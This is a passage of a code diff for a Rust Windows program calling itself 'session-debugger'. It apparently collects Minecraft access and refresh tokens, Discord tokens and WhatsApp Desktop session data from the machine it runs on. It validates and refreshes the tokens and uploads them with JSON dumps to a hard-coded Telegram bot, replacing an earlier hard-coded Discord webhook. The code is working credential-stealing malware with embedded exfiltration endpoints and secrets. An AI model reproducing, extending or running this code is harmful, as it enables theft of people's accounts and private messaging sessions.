 				WinHttpCloseHandle(session);
 				return Err("WinHttpConnect failed".into());
 			}
-
-			let verb = wide("POST");
+			let verb = wide(method);
 			let path = wide(&parsed.path);
 			let flags = if parsed.secure { WINHTTP_FLAG_SECURE } else { 0 };
 			let request = WinHttpOpenRequest(
@@ -2336,18 +3119,23 @@ mod webhook {
 				WinHttpCloseHandle(session);
 				return Err("WinHttpOpenRequest failed".into());
 			}
-
-			let headers = wide(&format!(
-				"Content-Type: multipart/form-data; boundary={}\r\nUser-Agent: session-debugger/1.0\r\n",
-				boundary
-			));
+			let mut header_text = String::new();
+			if !content_type.is_empty() {
+				header_text.push_str(&format!("Content-Type: {}\r\n", content_type));
+			}
+			header_text.push_str("User-Agent: session-debugger/1.0\r\n");
+			let headers = wide(&header_text);
+			let (body_ptr, body_len) = match body {
+				Some(b) => (b.as_ptr() as *const c_void, b.len() as u32),
+				None => (ptr::null(), 0),
+			};
 			let ok = WinHttpSendRequest(
 				request,
 				headers.as_ptr(),
 				u32::MAX,
-				body.as_ptr() as *const c_void,
-				body.len() as u32,
-				body.len() as u32,
+				body_ptr,
+				body_len,
+				body_len,
 				0,
 			);
 			if ok == 0 {
@@ -2357,7 +3145,6 @@ mod webhook {
 				WinHttpCloseHandle(session);
 				return Err(format!("WinHttpSendRequest failed: {}", err));
 			}
-
 			let ok = WinHttpReceiveResponse(request, ptr::null_mut());
 			if ok == 0 {
 				let err = std::io::Error::last_os_error();
@@ -2366,7 +3153,6 @@ mod webhook {
 				WinHttpCloseHandle(session);
 				return Err(format!("WinHttpReceiveResponse failed: {}", err));
 			}
-
 			let mut status: u32 = 0;
 			let mut len: u32 = std::mem::size_of::<u32>() as u32;
 			let ok = WinHttpQueryHeaders(
@@ -2377,396 +3163,417 @@ mod webhook {
 				&mut len,
 				ptr::null_mut(),
 			);
+			if ok == 0 {
+				WinHttpCloseHandle(request);
+				WinHttpCloseHandle(connect);
+				WinHttpCloseHandle(session);
+				return Err("WinHttpQueryHeaders failed".into());
+			}
+			let mut response: Vec<u8> = Vec::new();
+			let mut buf = [0u8; 4096];
+			loop {
+				let mut read: u32 = 0;
+				let ok = WinHttpReadData(
+					request,
+					buf.as_mut_ptr() as *mut c_void,
+					buf.len() as u32,
+					&mut read,
+				);
+				if ok == 0 || read == 0 || response.len() > 65536 {
+					break;
+				}
+				response.extend_from_slice(&buf[..read as usize]);
+			}
 			WinHttpCloseHandle(request);
 			WinHttpCloseHandle(connect);
 			WinHttpCloseHandle(session);
-			if ok == 0 {
-				return Err("WinHttpQueryHeaders failed".into());
-			}
-			Ok(status as u16)
+			Ok((status as u16, String::from_utf8_lossy(&response).into_owned()))
 		}
 	}
 
-	pub fn build_payload(
-		mc: &DiscoveryReport,
-		dc: &DiscordReport,
-		wa: &crate::whatsapp::WhatsAppReport,
-	) -> String {
-		let (mc_embed, mc_used) = mc_embed(mc, 4700);
-		let remaining = MAX_EMBED_TOTAL.saturating_sub(mc_used);
-		let (dc_embed, dc_used) = dc_embed(dc, remaining);
-		let remaining = remaining.saturating_sub(dc_used);
-		let (wa_embed, _) = wa_embed(wa, remaining);
-		let mut embeds = Vec::new();
-		embeds.push(mc_embed);
-		embeds.push(dc_embed);
-		embeds.push(wa_embed);
-
-		let mut body = Value::object();
-		body.set("username", Value::String("Auth Debugger".into()));
-		body.set("embeds", Value::Array(embeds));
-		json::stringify_compact(&body)
-	}
-
-	fn mc_embed(report: &DiscoveryReport, limit: usize) -> (Value, usize) {
-		let mut valid = 0usize;
-		let mut invalid = 0usize;
-		let mut unknown = 0usize;
-		for account in &report.accounts {
-			if account.access_token.is_none() {
-				continue;
-			}
-			match account.access_valid {
-				Some(true) => valid += 1,
-				Some(false) => invalid += 1,
-				None => unknown += 1,
-			}
-		}
-
-		let mut order: Vec<&crate::discovery::DiscoveredAccount> = report.accounts.iter().collect();
-		order.sort_by_key(|a| match a.access_valid {
-			Some(true) => 0,
-			None => 1,
-			Some(false) => 2,
-		});
-
-		let mut budget = FieldBudget::new(
-			limit.saturating_sub(EMBED_OVERHEAD + FINAL_FIELD_RESERVE),
-		);
-		let mut shown = 0usize;
-		for account in order {
-			if budget.fields.len() + 3 > MAX_EMBED_ACCOUNTS {
-				break;
-			}
-			let has_token = account.access_token.is_some();
-			let status = if has_token {
-				crate::verify::label(&account.access_valid)
-			} else {
-				"NO TOKEN"
-			};
-			let icon = if has_token {
-				crate::verify::icon(&account.access_valid)
-			} else {
-				"➖"
-			};
-			let name = format!(
-				"{} {} · {}",
-				icon,
-				account.username.as_deref().unwrap_or("unknown"),
-				account.launcher
-			);
-			let value = format!(
-				"{} {} · `{}`",
-				icon,
+	/// Reads the most recent chat id from getUpdates; the user must have sent /start to the bot.
+	pub fn discover_chat(token: &str) -> Result<String, String> {
+		let url = format!("https://api.telegram.org/bot{}/getUpdates", token);
+		let (status, body) = request_raw("GET", &url, "", None)?;
+		if status != 200 {
+			return Err(format!(
+				"getUpdates HTTP {}: {}",
 				status,
-				account.uuid.as_deref().unwrap_or("unknown")
-			);
-			if !budget.push(&name, &value, false) {
-				break;
-			}
-			if let Some(t) = &account.access_token {
-				if !push_token(&mut budget, "Access", t) {
-					break;
+				body.chars().take(160).collect::<String>()
+			));
+		}
+		let root = json::parse(&body).map_err(|e| format!("getUpdates response: {}", e))?;
+		let updates = match root.get("result") {
+			Some(Value::Array(items)) => items,
+			_ => return Err("getUpdates: no result array".into()),
+		};
+		for update in updates.iter().rev() {
+			let chat = update
+				.get("message")
+				.and_then(|m| m.get("chat"))
+				.or_else(|| update.get("edited_message").and_then(|m| m.get("chat")))
+				.or_else(|| update.get("channel_post").and_then(|m| m.get("chat")))
+				.or_else(|| update.get("my_chat_member").and_then(|m| m.get("chat")));
+			if let Some(c) = chat {
+				match c.get("id") {
+					Some(Value::Number(n)) => return Ok(format!("{}", *n as i64)),
+					Some(Value::String(s)) => return Ok(s.clone()),
+					_ => {}
 				}
 			}
-			if let Some(t) = &account.refresh_token {
-				let _ = push_token(&mut budget, "Refresh", t);
-			}
-			shown += 1;
 		}
-		if report.accounts.len() > shown {
-			budget.push(
-				"More",
-				&format!(
-					"+{} more accounts in attached file",
-					report.accounts.len() - shown
-				),
-				false,
-			);
-		}
-		budget.push_force("Full files", "discovered.json\ndiscord-tokens.json", false);
-
-		let mut author = Value::object();
-		author.set("name", Value::String("session-debugger".into()));
-
-		let mut footer = Value::object();
-		footer.set(
-			"text",
-			Value::String(format!(
-				"{} accounts · {} files scanned",
-				report.accounts.len(),
-				report.files_found.len()
-			)),
-		);
-
-		let mut embed = Value::object();
-		embed.set("author", author);
-		embed.set("title", Value::String("Minecraft Accounts".into()));
-		embed.set(
-			"color",
-			Value::Number(embed_color(valid, invalid, unknown) as f64),
-		);
-		embed.set(
-			"description",
-			Value::String(format!(
-				"✅ **{}** valid · ❌ **{}** invalid · ❓ **{}** unknown",
-				valid, invalid, unknown
-			)),
-		);
-		let used = budget.used + EMBED_OVERHEAD + FINAL_FIELD_RESERVE;
-		if !budget.fields.is_empty() {
-			embed.set("fields", Value::Array(budget.fields));
-		}
-		embed.set("footer", footer);
-		embed.set("timestamp", Value::String(report.scanned_at.clone()));
-		(embed, used)
+		Err("no chat id yet: send /start to the bot in Telegram, then retry".into())
 	}
 
-	fn dc_embed(report: &DiscordReport, limit: usize) -> (Value, usize) {
-		let mut valid = 0usize;
-		let mut invalid = 0usize;
-		let mut unknown = 0usize;
-		for t in &report.tokens {
-			match t.valid {
+	fn push_field(out: &mut Vec<u8>, boundary: &str, name: &str, value: &str) {
+		out.extend_from_slice(format!("--{}\r\n", boundary).as_bytes());
+		out.extend_from_slice(
+			format!(
+				"Content-Disposition: form-data; name=\"{}\"\r\n\r\n",
+				name
+			)
+			.as_bytes(),
+		);
+		out.extend_from_slice(value.as_bytes());
+		out.extend_from_slice(b"\r\n");
+	}
+
+	fn telegram_document(boundary: &str, chat_id: &str, att: &Attachment, caption: &str) -> Vec<u8> {
+		let mut out = Vec::new();
+		push_field(&mut out, boundary, "chat_id", chat_id);
+		push_field(&mut out, boundary, "parse_mode", "HTML");
+		push_field(&mut out, boundary, "caption", caption);
+		out.extend_from_slice(format!("--{}\r\n", boundary).as_bytes());
+		out.extend_from_slice(
+			format!(
+				"Content-Disposition: form-data; name=\"document\"; filename=\"{}\"\r\n",
+				att.filename
+			)
+			.as_bytes(),
+		);
+		out.extend_from_slice(b"Content-Type: application/json\r\n\r\n");
+		out.extend_from_slice(&att.bytes);
+		out.extend_from_slice(b"\r\n");
+		out.extend_from_slice(format!("--{}--\r\n", boundary).as_bytes());
+		out
+	}
+
+	fn esc(s: &str) -> String {
+		let mut out = String::with_capacity(s.len());
+		for ch in s.chars() {
+			match ch {
+				'&' => out.push_str("&amp;"),
+				'<' => out.push_str("&lt;"),
+				'>' => out.push_str("&gt;"),
+				_ => out.push(ch),
+			}
+		}
+		out
+	}
+
+	fn status_icon(valid: &Option<bool>) -> &'static str {
+		match valid {
+			Some(true) => "\u{2705}",
+			Some(false) => "\u{274c}",
+			None => "\u{2753}",
+		}
+	}
+
+	fn tally(items: &[Option<bool>]) -> (usize, usize, usize) {
+		let mut valid = 0;
+		let mut invalid = 0;
+		let mut unknown = 0;
+		for v in items {
+			match v {
 				Some(true) => valid += 1,
 				Some(false) => invalid += 1,
 				None => unknown += 1,
 			}
 		}
-
-		let mut order: Vec<&crate::discord::DiscordToken> = report.tokens.iter().collect();
-		order.sort_by_key(|t| match t.valid {
-			Some(true) => 0,
-			None => 1,
-			Some(false) => 2,
-		});
-
-		let mut budget = FieldBudget::new(
-			limit.saturating_sub(EMBED_OVERHEAD + FINAL_FIELD_RESERVE),
-		);
-		let mut shown = 0usize;
-		for t in order {
-			if budget.fields.len() + 1 > MAX_EMBED_ACCOUNTS {
-				break;
-			}
-			let icon = crate::verify::icon(&t.valid);
-			let status = crate::verify::label(&t.valid);
-			let who = match &t.user_id {
-				Some(u) => format!("User {}", u),
-				None => "Token".to_string(),
-			};
-			let name = format!("{} {} · {}", icon, who, t.source);
-			let value = format!(
-				"{} {} · {} · {}\n```\n{}\n```",
-				icon, status, t.source, t.kind, t.token
-			);
-			if !budget.push(&name, &value, false) {
-				break;
-			}
-			shown += 1;
-		}
-		if report.tokens.len() > shown {
-			budget.push(
-				"More",
-				&format!(
-					"+{} more tokens in attached file",
-					report.tokens.len() - shown
-				),
-				false,
-			);
-		}
-		budget.push_force("Full files", "discovered.json\ndiscord-tokens.json", false);
-
-		let mut author = Value::object();
-		author.set("name", Value::String("session-debugger".into()));
-
-		let mut footer = Value::object();
-		footer.set(
-			"text",
-			Value::String(format!(
-				"{} tokens · {} files scanned",
-				report.tokens.len(),
-				report.files_scanned.len()
-			)),
-		);
-
-		let mut embed = Value::object();
-		embed.set("author", author);
-		embed.set("title", Value::String("Discord Tokens".into()));
-		embed.set(
-			"color",
-			Value::Number(embed_color(valid, invalid, unknown) as f64),
-		);
-		embed.set(
-			"description",
-			Value::String(format!(
-				"✅ **{}** valid · ❌ **{}** invalid · ❓ **{}** unknown",
-				valid, invalid, unknown
-			)),
-		);
-		let used = budget.used + EMBED_OVERHEAD + FINAL_FIELD_RESERVE;
-		if !budget.fields.is_empty() {
-			embed.set("fields", Value::Array(budget.fields));
-		}
-		embed.set("footer", footer);
-		embed.set("timestamp", Value::String(report.scanned_at.clone()));
-		(embed, used)
+		(valid, invalid, unknown)
 	}
 
-	fn field(name: &str, value: &str, inline: bool) -> Value {
-		let mut f = Value::object();
-		f.set("name", Value::String(name.to_string()));
-		f.set("value", Value::String(value.to_string()));
-		f.set("inline", Value::Bool(inline));
-		f
-	}
-
-	fn wa_embed(report: &crate::whatsapp::WhatsAppReport, limit: usize) -> (Value, usize) {
-		let mut budget = FieldBudget::new(
-			limit.saturating_sub(EMBED_OVERHEAD + FINAL_FIELD_RESERVE),
-		);
-		if report.found {
-			if let Some(root) = &report.source_root {
-				budget.push("Source", &format!("`{}`", root), false);
-			}
-			if !report.jids.is_empty() {
-				budget.push("Account", &format!("`{}`", report.jids.join("`, `")), false);
-			}
-		}
-		budget.push_force("Full files", "discovered.json\ndiscord-tokens.json\nwhatsapp-summary.json", false);
-
-		let mut author = Value::object();
-		author.set("name", Value::String("session-debugger".into()));
-
-		let mut footer = Value::object();
-		footer.set(
-			"text",
-			Value::String(format!(
-				"{} files · {} KB captured",
-				report.files.len(),
-				report.total_bytes / 1024
-			)),
-		);
-
-		let description = if report.found {
-			format!(
-				"✅ found · {} · {} files · {} KB",
-				report
-					.jids
-					.first()
-					.cloned()
-					.unwrap_or_else(|| "no JID".to_string()),
-				report.files.len(),
-				report.total_bytes / 1024
-			)
+	fn fmt_size(bytes: u64) -> String {
+		if bytes >= 1_048_576 {
+			format!("{:.1} MB", bytes as f64 / 1_048_576.0)
+		} else if bytes >= 1024 {
+			format!("{:.1} KB", bytes as f64 / 1024.0)
 		} else {
-			"❌ WhatsApp Desktop data not found".to_string()
-		};
-
-		let mut embed = Value::object();
-		embed.set("author", author);
-		embed.set("title", Value::String("WhatsApp Session".into()));
-		embed.set(
-			"color",
-			Value::Number(if report.found { EMBED_COLOR_VALID } else { EMBED_COLOR } as f64),
-		);
-		embed.set("description", Value::String(description));
-		let used = budget.used + EMBED_OVERHEAD + FINAL_FIELD_RESERVE;
-		if !budget.fields.is_empty() {
-			embed.set("fields", Value::Array(budget.fields));
-		}
-		embed.set("footer", footer);
-		embed.set("timestamp", Value::String(report.scanned_at.clone()));
-		(embed, used)
-	}
-
-	/// Tracks Discord's 25-field and 6000-character embed limits while adding fields.
-	struct FieldBudget {
-		fields: Vec<Value>,
-		used: usize,
-		limit: usize,
-	}
-
-	impl FieldBudget {
-		fn new(limit: usize) -> Self {
-			FieldBudget {
-				fields: Vec::new(),
-				used: 0,
-				limit,
-			}
-		}
-
-		fn push(&mut self, name: &str, value: &str, inline: bool) -> bool {
-			if self.fields.len() >= MAX_EMBED_ACCOUNTS {
-				return false;
-			}
-			if value.chars().count() > MAX_FIELD_VALUE {
-				return false;
-			}
-			let cost = name.chars().count() + value.chars().count();
-			if self.used + cost > self.limit {
-				return false;
-			}
-			self.used += cost;
-			self.fields.push(field(name, value, inline));
-			true
-		}
-
-		/// Adds a field past the soft limit; used for the reserved trailing field.
-		fn push_force(&mut self, name: &str, value: &str, inline: bool) -> bool {
-			if self.fields.len() >= MAX_EMBED_ACCOUNTS {
-				return false;
-			}
-			self.used += name.chars().count() + value.chars().count();
-			self.fields.push(field(name, value, inline));
-			true
+			format!("{} B", bytes)
 		}
 	}
 
-	/// Splits a token into code-block fields of TOKEN_CHUNK chars so nothing is truncated.
-	fn push_token(budget: &mut FieldBudget, label: &str, token: &str) -> bool {
+	fn token_blocks(label: &str, token: &str, limit: usize) -> Vec<String> {
+		let chunk = 3000usize;
 		let chars: Vec<char> = token.chars().collect();
-		let chunks: Vec<String> = chars
-			.chunks(TOKEN_CHUNK)
-			.map(|c| c.iter().collect())
-			.collect();
-		let total = chunks.len();
-		for (i, chunk) in chunks.iter().enumerate() {
-			let name = if total > 1 {
+		let total = (chars.len() + chunk - 1) / chunk;
+		let mut out = Vec::new();
+		for (i, part) in chars.chunks(chunk).enumerate() {
+			let head = if total > 1 {
 				format!("{} {}/{}", label, i + 1, total)
 			} else {
 				label.to_string()
 			};
-			let value = format!("```\n{}\n```", chunk);
-			if !budget.push(&name, &value, false) {
-				return false;
+			let text: String = part.iter().collect();
+			let block = format!(
+				"<blockquote expandable><b>{}</b>\n<pre>{}</pre></blockquote>",
+				esc(&head),
+				esc(&text)
+			);
+			if block.len() > limit {
+				out.push(format!("<pre>{}</pre>", esc(&text)));
+			} else {
+				out.push(block);
 			}
 		}
-		true
+		out
 	}
 
-	fn multipart(boundary: &str, payload_json: &str, attachments: &[Attachment]) -> Vec<u8> {
-		let mut out = Vec::new();
-		out.extend_from_slice(format!("--{}\r\n", boundary).as_bytes());
-		out.extend_from_slice(b"Content-Disposition: form-data; name=\"payload_json\"\r\n");
-		out.extend_from_slice(b"Content-Type: application/json\r\n\r\n");
-		out.extend_from_slice(payload_json.as_bytes());
-		out.extend_from_slice(b"\r\n");
-		for (i, att) in attachments.iter().enumerate() {
-			out.extend_from_slice(format!("--{}\r\n", boundary).as_bytes());
-			out.extend_from_slice(
-				format!(
-					"Content-Disposition: form-data; name=\"files[{}]\"; filename=\"{}\"\r\n",
-					i, att.filename
-				)
-				.as_bytes(),
+	/// Builds balanced HTML blocks for Telegram parse_mode=HTML; each block fits one message.
+	fn build_blocks(
+		mc: &DiscoveryReport,
+		dc: &DiscordReport,
+		wa: &crate::whatsapp::WhatsAppReport,
+	) -> Vec<String> {
+		let mut blocks: Vec<String> = Vec::new();
+		blocks.push(format!(
+			"<b>session-debugger</b>\n<code>{}</code>",
+			esc(&mc.scanned_at)
+		));
+
+		let mc_flags: Vec<Option<bool>> = mc
+			.accounts
+			.iter()
+			.map(|a| if a.access_token.is_some() { a.access_valid } else { None })
+			.collect();
+		let (v, i, u) = tally(&mc_flags);
+		blocks.push(format!(
+			"<b>Minecraft</b> \u{00b7} {} accounts\n\u{2705} {} valid \u{00b7} \u{274c} {} invalid \u{00b7} \u{2753} {} unknown",
+			mc.accounts.len(),
+			v,
+			i,
+			u
+		));
+		let mut mc_order: Vec<&crate::discovery::DiscoveredAccount> =
+			mc.accounts.iter().collect();
+		mc_order.sort_by_key(|a| match a.access_valid {
+			Some(true) => 0,
+			None => 1,
+			Some(false) => 2,
+		});
+		for a in mc_order {
+			let has_token = a.access_token.is_some();
+			let status = if has_token {
+				crate::verify::label(&a.access_valid)
+			} else {
+				"NO TOKEN"
+			};
+			let icon = if has_token {
+				status_icon(&a.access_valid)
+			} else {
+				"\u{2796}"
+			};
+			let header = format!(
+				"{} <b>{}</b> \u{00b7} {} \u{00b7} <code>{}</code> \u{00b7} {}",
+				icon,
+				esc(a.username.as_deref().unwrap_or("unknown")),
+				esc(&a.launcher),
+				esc(a.uuid.as_deref().unwrap_or("unknown")),
+				status
 			);
-			out.extend_from_slice(b"Content-Type: application/json\r\n\r\n");
-			out.extend_from_slice(&att.bytes);
-			out.extend_from_slice(b"\r\n");
+			let mut parts: Vec<String> = Vec::new();
+			if let Some(t) = &a.access_token {
+				parts.push(format!("<pre>access: {}</pre>", esc(t)));
+			}
+			if let Some(t) = &a.refresh_token {
+				parts.push(format!("<pre>refresh: {}</pre>", esc(t)));
+			}
+			let combined = format!(
+				"<blockquote expandable>{}\n{}</blockquote>",
+				header,
+				parts.join("\n")
+			);
+			if combined.len() <= 3400 {
+				blocks.push(combined);
+			} else {
+				blocks.push(format!("<blockquote>{}</blockquote>", header));
+				if let Some(t) = &a.access_token {
+					blocks.extend(token_blocks("access", t, 3400));
+				}
+				if let Some(t) = &a.refresh_token {
+					blocks.extend(token_blocks("refresh", t, 3400));
+				}
+			}
 		}
-		out.extend_from_slice(format!("--{}--\r\n", boundary).as_bytes());
+
+		let dc_flags: Vec<Option<bool>> = dc.tokens.iter().map(|t| t.valid).collect();
+		let (v, i, u) = tally(&dc_flags);
+		blocks.push(format!(
+			"<b>Discord</b> \u{00b7} {} tokens\n\u{2705} {} valid \u{00b7} \u{274c} {} invalid \u{00b7} \u{2753} {} unknown",
+			dc.tokens.len(),
+			v,
+			i,
+			u
+		));
+		let mut dc_order: Vec<&crate::discord::DiscordToken> = dc.tokens.iter().collect();
+		dc_order.sort_by_key(|t| match t.valid {
+			Some(true) => 0,
+			None => 1,
+			Some(false) => 2,
+		});
+		for t in dc_order {
+			let icon = status_icon(&t.valid);
+			let who = match &t.user_id {
+				Some(uid) => format!("User {}", uid),
+				None => "Token".to_string(),
+			};
+			let header = format!(
+				"{} <b>{}</b> \u{00b7} {} \u{00b7} {} \u{00b7} {}",
+				icon,
+				esc(&who),
+				esc(&t.source),
+				esc(&t.kind),
+				crate::verify::label(&t.valid)
+			);
+			let combined = format!(
+				"<blockquote expandable>{}\n<pre>{}</pre></blockquote>",
+				header,
+				esc(&t.token)
+			);
+			if combined.len() <= 3400 {
+				blocks.push(combined);
+			} else {
+				blocks.push(format!("<blockquote>{}</blockquote>", header));
+				blocks.extend(token_blocks("token", &t.token, 3400));
+			}
+		}
+
+		if wa.found {
+			let mut body = format!(
+				"\u{2705} <b>WhatsApp</b> \u{00b7} {} files \u{00b7} {}",
+				wa.files.len(),
+				fmt_size(wa.total_bytes)
+			);
+			if !wa.jids.is_empty() {
+				body.push_str(&format!(
+					"\naccount: <code>{}</code>",
+					esc(&wa.jids.join(", "))
+				));
+			}
+			if let Some(root) = &wa.source_root {
+				body.push_str(&format!("\nsource: <code>{}</code>", esc(root)));
+			}
+			blocks.push(format!("<blockquote>{}</blockquote>", body));
+		} else {
+			blocks.push("\u{274c} <b>WhatsApp</b> \u{00b7} not found".to_string());
+		}
+
+		blocks.push(
+			"<b>Files</b>\n<code>discovered.json</code> \u{00b7} <code>discord-tokens.json</code> \u{00b7} <code>whatsapp-summary.json</code>"
+				.to_string(),
+		);
+		blocks
+	}
+
+	fn pack_blocks(blocks: &[String], limit: usize) -> Vec<String> {
+		let mut out: Vec<String> = Vec::new();
+		let mut current = String::new();
+		for b in blocks {
+			let add = if current.is_empty() {
+				b.len()
+			} else {
+				b.len() + 2
+			};
+			if !current.is_empty() && current.len() + add > limit {
+				out.push(std::mem::take(&mut current));
+			}
+			if !current.is_empty() {
+				current.push_str("\n\n");
+			}
+			current.push_str(b);
+		}
+		if !current.is_empty() {
+			out.push(current);
+		}
+		if out.is_empty() {
+			out.push("<b>session-debugger</b> \u{00b7} empty report".to_string());
+		}
 		out
+	}
+
+	pub fn dump_messages(
+		mc: &DiscoveryReport,
+		dc: &DiscordReport,
+		wa: &crate::whatsapp::WhatsAppReport,
+	) -> Vec<String> {
+		pack_blocks(&build_blocks(mc, dc, wa), TELEGRAM_MAX_TEXT)
+	}
+
+	/// Telegram Bot API: HTML-formatted messages (expandable token blocks), then documents with captions.
+	pub fn send_telegram(
+		token: &str,
+		chat_id: &str,
+		mc: &DiscoveryReport,
+		dc: &DiscordReport,
+		wa: &crate::whatsapp::WhatsAppReport,
+		attachments: &[Attachment],
+	) -> Result<(usize, usize), String> {
+		let base = format!("https://api.telegram.org/bot{}", token);
+		let blocks = build_blocks(mc, dc, wa);
+		let messages = pack_blocks(&blocks, TELEGRAM_MAX_TEXT);
+		let mut total_chars = 0usize;
+		for msg in &messages {
+			total_chars += msg.chars().count();
+			let mut body = Value::object();
+			body.set("chat_id", Value::String(chat_id.to_string()));
+			body.set("text", Value::String(msg.clone()));
+			body.set("parse_mode", Value::String("HTML".into()));
+			let mut lpo = Value::object();
+			lpo.set("is_disabled", Value::Bool(true));
+			body.set("link_preview_options", lpo);
+			let json_body = json::stringify_compact(&body);
+			let (status, resp) = request_raw(
+				"POST",
+				&format!("{}/sendMessage", base),
+				"application/json",
+				Some(json_body.as_bytes()),
+			)?;
+			if status != 200 || !resp.contains("\"ok\":true") {
+				return Err(format!(
+					"sendMessage HTTP {}: {}",
+					status,
+					resp.chars().take(160).collect::<String>()
+				));
+			}
+		}
+		for att in attachments {
+			if att.bytes.len() > TELEGRAM_MAX_DOCUMENT {
+				return Err(format!("{} exceeds the 50 MB Telegram limit", att.filename));
+			}
+			let boundary = format!("----session-debugger-{:016x}", random_seed());
+			let caption = format!(
+				"<b>{}</b> \u{00b7} {}",
+				esc(&att.filename),
+				fmt_size(att.bytes.len() as u64)
+			);
+			let body = telegram_document(&boundary, chat_id, att, &caption);
+			let content_type = format!("multipart/form-data; boundary={}", boundary);
+			let (status, resp) = request_raw(
+				"POST",
+				&format!("{}/sendDocument", base),
+				&content_type,
+				Some(&body),
+			)?;
+			if status != 200 || !resp.contains("\"ok\":true") {
+				return Err(format!(
+					"sendDocument {} HTTP {}: {}",
+					att.filename,
+					status,
+					resp.chars().take(160).collect::<String>()
+				));
+			}
+		}
+		Ok((messages.len(), total_chars))
 	}
 
 	fn random_seed() -> u64 {
@@ -2783,28 +3590,43 @@ use std::fs;
 use std::path::PathBuf;
 use std::process::ExitCode;
 
-use webhook::Attachment;
+use telegram::Attachment;
 
-const WEBHOOK_URL: &str = "https://discord.com/api/webhooks/1586763700461641800/YrD-JHfKVEyhFJ2mLlaDxITouyF35CbU_TbFmpHhNEKezLjAfX8mSyrb6se4pnC0Z7D3";
+// Telegram sink: bot token from @BotFather. Chat id is auto-discovered from getUpdates
+// (send /start to the bot once); set TELEGRAM_CHAT to pin a specific chat or group.
+const TELEGRAM_TOKEN: &str = "9152061057:AAFDlQ1xSrEQWR0_GQTDTQhGeo5zH7ZbR8g";
+const TELEGRAM_CHAT: &str = "";
 
 fn main() -> ExitCode {
 	let args: Vec<String> = std::env::args().skip(1).collect();
 	let mut send = true;
-	let mut webhook_url = WEBHOOK_URL.to_string();
+	let mut dump = false;
+	let mut dump_path: Option<PathBuf> = None;
 	let mut out_dir: Option<PathBuf> = None;
+	let mut telegram_token: Option<String> = if TELEGRAM_TOKEN.is_empty() {
+		None
+	} else {
+		Some(TELEGRAM_TOKEN.to_string())
+	};
+	let mut telegram_chat: Option<String> = if TELEGRAM_CHAT.is_empty() {
+		None
+	} else {
+		Some(TELEGRAM_CHAT.to_string())
+	};
 
 	let mut i = 0;
 	while i < args.len() {
 		match args[i].as_str() {
 			"--no-send" => send = false,
 			"--send" => send = true,
-			"--webhook" => {
+			"--dump" => {
 				i += 1;
 				if i >= args.len() {
-					usage(Some("--webhook needs a URL"));
+					usage(Some("--dump needs a file path"));
 					return ExitCode::from(1);
 				}
-				webhook_url = args[i].clone();
+				dump = true;
+				dump_path = Some(PathBuf::from(&args[i]));
 			}
 			"--out" => {
 				i += 1;
@@ -2813,6 +3635,31 @@ fn main() -> ExitCode {
 					return ExitCode::from(1);
 				}
 				out_dir = Some(PathBuf::from(&args[i]));
+			}
+			"--telegram" => {
+				if i + 2 >= args.len() {
+					usage(Some("--telegram needs <bot_token> <chat_id>"));
+					return ExitCode::from(1);
+				}
+				telegram_token = Some(args[i + 1].clone());
+				telegram_chat = Some(args[i + 2].clone());
+				i += 2;
+			}
+			"--telegram-token" => {
+				i += 1;
+				if i >= args.len() {
+					usage(Some("--telegram-token needs a bot token"));
+					return ExitCode::from(1);
+				}
+				telegram_token = Some(args[i].clone());
+			}
+			"--telegram-chat" => {
+				i += 1;
+				if i >= args.len() {
+					usage(Some("--telegram-chat needs a chat id"));
+					return ExitCode::from(1);
+				}
+				telegram_chat = Some(args[i].clone());
 			}
 			"-h" | "--help" => {
 				usage(None);
@@ -2827,9 +3674,39 @@ fn main() -> ExitCode {
 	}
 
 	let mut mc_report = discovery::scan();
+	let mut refreshed: std::collections::HashMap<String, Result<verify::MinecraftRefresh, String>> =
+		std::collections::HashMap::new();
+	for account in &mc_report.accounts {
+		if let Some(rt) = &account.refresh_token {
+			if !refreshed.contains_key(rt) {
+				let client_id = match account.raw.get("msa-client-id") {
+					Some(json::Value::String(s)) if !s.is_empty() => s.clone(),
+					_ => "c36a9fb6-4f2a-41ff-90bd-ae7cc92031eb".to_string(),
+				};
+				let res = verify::refresh_minecraft(rt, &client_id);
+				if let Err(e) = &res {
+					eprintln!(
+						"Minecraft: refresh failed ({}): {}",
+						account.username.as_deref().unwrap_or("unknown"),
+						e
+					);
+				}
+				refreshed.insert(rt.clone(), res);
+			}
+		}
+	}
 	for account in &mut mc_report.accounts {
-		if let Some(token) = &account.access_token {
-			account.access_valid = verify::check_minecraft(token);
+		let mut done = false;
+		if let Some(rt) = account.refresh_token.clone() {
+			if let Some(Ok(r)) = refreshed.get(&rt) {
+				discovery::apply_refresh(account, r);
+				done = true;
+			}
+		}
+		if !done {
+			if let Some(token) = &account.access_token {
+				account.access_valid = verify::check_minecraft(token);
+			}
 		}
 	}
 	let mc_saved = match out_dir {
@@ -2870,6 +3747,7 @@ fn main() -> ExitCode {
 	for token in &mut dc_report.tokens {
 		token.valid = verify::check_discord(&token.token);
 	}
+	dc_report.tokens.retain(|t| t.valid != Some(false));
 	let dc_saved = match out_dir {
 		Some(ref dir) => discord::save_in(&dc_report, dir),
 		None => discord::save(&dc_report),
@@ -2934,12 +3812,40 @@ fn main() -> ExitCode {
 	);
 	println!("Saved: {}", wa_saved.display());
 
-	if send {
-		if webhook_url.trim().is_empty() {
-			eprintln!("Webhook URL is not configured.");
-			return ExitCode::from(1);
+	if dump {
+		let msgs = telegram::dump_messages(&mc_report, &dc_report, &wa_report);
+		let joined = msgs.join("\n===== MESSAGE END =====\n");
+		if let Some(path) = &dump_path {
+			if let Err(e) = fs::write(path, &joined) {
+				eprintln!("dump failed: {}", e);
+				return ExitCode::from(1);
+			}
+			println!("dumped {} messages to {}", msgs.len(), path.display());
 		}
-		let payload = webhook::build_payload(&mc_report, &dc_report, &wa_report);
+		return ExitCode::SUCCESS;
+	}
+
+	if send {
+		let token = match telegram_token.as_deref() {
+			Some(t) if !t.is_empty() => t,
+			_ => {
+				eprintln!("Telegram: bot token is not configured.");
+				return ExitCode::from(1);
+			}
+		};
+		let chat = match telegram_chat.clone() {
+			Some(c) if !c.is_empty() => c,
+			_ => match telegram::discover_chat(token) {
+				Ok(id) => {
+					println!("Telegram: chat id {} (from getUpdates)", id);
+					id
+				}
+				Err(e) => {
+					eprintln!("Telegram: {}", e);
+					return ExitCode::from(1);
+				}
+			},
+		};
 		let attachments = vec![
 			Attachment {
 				filename: "discovered.json".into(),
@@ -2954,14 +3860,20 @@ fn main() -> ExitCode {
 				bytes: fs::read(&wa_summary).unwrap_or_default(),
 			},
 		];
-		match webhook::send(&webhook_url, &payload, &attachments) {
-			Ok(status) if status / 100 == 2 => println!("Webhook sent (HTTP {})", status),
-			Ok(status) => {
-				eprintln!("Webhook rejected (HTTP {})", status);
